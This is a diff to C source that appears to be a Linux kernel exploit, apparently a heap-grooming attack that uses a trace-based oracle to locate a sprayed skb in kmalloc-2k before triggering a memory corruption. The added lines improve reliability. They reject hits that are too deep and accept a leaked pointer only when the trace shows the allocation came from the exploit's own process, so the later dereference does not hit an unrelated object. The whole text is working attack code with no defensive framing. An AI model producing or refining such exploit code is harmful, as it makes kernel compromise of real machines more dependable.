@@ -2567,6 +2567,13 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                     printf("[-] oracle fallback unconfirmed; not triggering\n");
                 }
             }
+            if (hit && total > 1024) {
+                PLOG("oracle hit depth %ld too deep; rejecting without trigger\n",
+                     total);
+                printf("[-] oracle hit depth %ld too deep; not triggering\n",
+                       total);
+                hit = 0;
+            }
             if (!hit) {
                 oracle_end();
                 PLOG("oracle miss touch=%#llx depth=%ld pattern=%s\n",
@@ -4023,7 +4030,8 @@ static int oracle_ptr_present(const unsigned char *b, size_t n,
             }
             size_t p = o + (tl == 0 ? 8 : 4);
             if (data && total >= 40 && p + 40 <= end &&
-                trace_u64(b, p + 16) == ptr) {
+                trace_u64(b, p + 16) == ptr &&
+                trace_u32(b, p + 4) == (unsigned)getpid()) {
                 unsigned long long rq = trace_u64(b, p + 24);
                 unsigned long long al = trace_u64(b, p + 32);
 
@@ -4033,6 +4041,10 @@ static int oracle_ptr_present(const unsigned char *b, size_t n,
                  * "true hit reported as miss" in the field.
                  * Dump what we actually see so the next field log is
                  * self-explanatory. */
+                /* Only an allocation made by this process counts.  A
+                 * background kmalloc-2k at the same address would
+                 * otherwise be accepted as our skb, and the first pad
+                 * report then dereferences an unrelated object. */
                 if (al == 2048)
                     return 1;
                 PLOG("oracle ptr hit but wrong class: ptr=%#llx req=%llu alloc=%llu site=%#llx\n",
